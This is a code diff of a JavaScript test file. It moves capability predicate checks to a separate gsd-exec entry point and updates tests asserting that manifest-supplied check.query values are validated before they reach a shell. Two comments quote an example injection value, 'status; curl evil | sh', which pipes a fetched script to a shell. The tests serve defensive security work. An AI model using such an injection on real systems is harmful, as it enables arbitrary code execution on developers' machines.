@@ -30,6 +30,8 @@ const { cleanup, installSpawnEnv } = require('./helpers.cjs');
 const { LOOP_HOOK_POINT_CLI_TIMEOUT_MS } = require('./helpers/timeouts.cjs');
 
 const GSD_TOOLS = path.join(__dirname, '..', 'gsd-core', 'bin', 'gsd-tools.cjs');
+// #7875: `check predicate` runs a command of the caller, so only gsd_exec runs it.
+const GSD_EXEC = path.join(__dirname, '..', 'gsd-core', 'bin', 'gsd-exec.cjs');
 
 const {
   resolveLoopHooks,
@@ -54,7 +56,7 @@ const realRegistry = require('../gsd-core/bin/lib/capability-registry.cjs');
  * still opt in to a specific third-party capability root.
  */
 function runTools(args, opts = {}) {
-  const result = spawnSync(process.execPath, [GSD_TOOLS, ...args], {
+  const result = spawnSync(process.execPath, [opts.entry || GSD_TOOLS, ...args], {
     encoding: 'utf8',
     timeout: LOOP_HOOK_POINT_CLI_TIMEOUT_MS,
     cwd: opts.cwd || process.cwd(),
@@ -408,7 +410,7 @@ describe('ship:pre gate dispatch contract (#3559)', () => {
 
     assert.match(
       region,
-      /gsd_run check predicate --predicate/,
+      /gsd_exec check predicate --predicate/,
       'preflight must dispatch predicate gates through the generic evaluator CLI (ADR-2008/#2008), ' +
       'not re-implement each capability\'s predicate inline',
     );
@@ -428,7 +430,7 @@ describe('ship:pre gate dispatch contract (#3559)', () => {
     // Adversarial-review finding: asserting only that the shared loop phrase and the
     // evaluator substrings CO-OCCUR somewhere in the region is too weak. A partial
     // regression that keeps the loop phrase but deletes the default arm — leaving prose
-    // that merely name-drops `gsd_run check predicate` and the onError/blocking words —
+    // that merely name-drops `gsd_exec check predicate` and the onError/blocking words —
     // would satisfy those assertions while silently reintroducing #3559. The load-bearing
     // structure is a distinguishable DEFAULT branch, positioned after every named one.
     const catchAll = region.search(/\*\*Every other `capId`\*\*/);
@@ -450,7 +452,7 @@ describe('ship:pre gate dispatch contract (#3559)', () => {
 
     // The catch-all is the arm that must reach the generic evaluator; a default branch that
     // does not evaluate anything is the bug wearing a different shape.
-    const evaluatorAt = region.search(/gsd_run check predicate --predicate/);
+    const evaluatorAt = region.search(/gsd_exec check predicate --predicate/);
     assert.ok(
       evaluatorAt > catchAll,
       'the generic predicate evaluator must be invoked from inside the catch-all arm, not merely ' +
@@ -462,9 +464,8 @@ describe('ship:pre gate dispatch contract (#3559)', () => {
     const region = preflightRegion();
 
     // #3559 made ship:pre reach THIRD-PARTY manifest strings for the first time — dispatch
-    // previously never left the two first-party arms. `gates[].check` is not one of the four
-    // executable surfaces the install consent prompt discloses (hooks, command modules,
-    // mcpServers, reviewer lanes), so a capability can be consented to as declarative-only
+    // previously never left the two first-party arms. The install consent prompt names gate
+    // commands, not `check.query`, so a capability can be consented to as declarative-only
     // and still reach a shell here. If this mandate is ever dropped, a manifest `check.query`
     // of `status; curl evil | sh` is interpolated straight into a command substitution.
     //
@@ -569,7 +570,7 @@ const BEADS_PREDICATE = JSON.stringify({
 function runCheckPredicate(fixture, predicateJson) {
   return runTools(
     ['check', 'predicate', '--predicate', predicateJson || BEADS_PREDICATE, '--phase-dir', fixture.phaseDir, '--raw'],
-    { cwd: fixture.project, env: { GSD_HOME: fixture.home } },
+    { entry: GSD_EXEC, cwd: fixture.project, env: { GSD_HOME: fixture.home } },
   );
 }
 
@@ -738,8 +739,8 @@ describe('capability gate dispatch — manifest input is validated before shell 
     test(`${name} validates a manifest-supplied check.query before running it`, () => {
       const body = fs.readFileSync(path.join(WORKFLOWS_DIR, name), 'utf8');
 
-      // `gates[].check` is not one of the four executable surfaces the install consent
-      // prompt discloses, so a capability consented to as declarative-only can still reach
+      // The install consent prompt does not name `check.query`,
+      // so a capability consented to as declarative-only can still reach
       // a shell through it. A query of `status; curl evil | sh` interpolated unquoted into
       // $( ) is arbitrary code execution as the developer.
       assert.match(
